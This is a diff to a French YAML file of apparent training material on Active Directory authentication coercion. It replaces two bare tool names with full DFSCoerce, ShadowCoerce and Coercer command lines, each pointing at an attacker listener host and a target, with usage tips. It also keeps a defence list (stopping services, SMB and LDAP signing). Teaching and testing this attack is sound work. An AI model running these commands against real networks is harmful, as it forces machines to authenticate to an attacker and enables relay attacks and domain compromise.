@@ -39,5 +39,6 @@ sections:
       - "**Parade** : services inutiles arrêtés, signature SMB et LDAP."
   - titre: Outils
     points:
-      - "`dfscoerce.py`, `ShadowCoerce.py`"
-      - "`coercer` — tous les canaux en un outil"
+
+      - "`dfscoerce.py -u utilisateur -p motdepasse -d domaine.lab hote-attaquant.domaine.lab cible.domaine.lab` (Wh04m1001/DFSCoerce) — MS-DFSNM, mêmes cibles que PetitPotam ; un « pipe not found » en réponse ne signifie pas que la coercition a échoué."
+      - "`shadowcoerce.py -d domaine.lab -u utilisateur -p motdepasse hote-attaquant.domaine.lab cible.domaine.lab` (FssAgent `IsPathSupported` ; relancer deux fois si rien ne passe) ; `coercer coerce -u … -p … --target <ip> --listener-ip <ip>` couvre les deux."
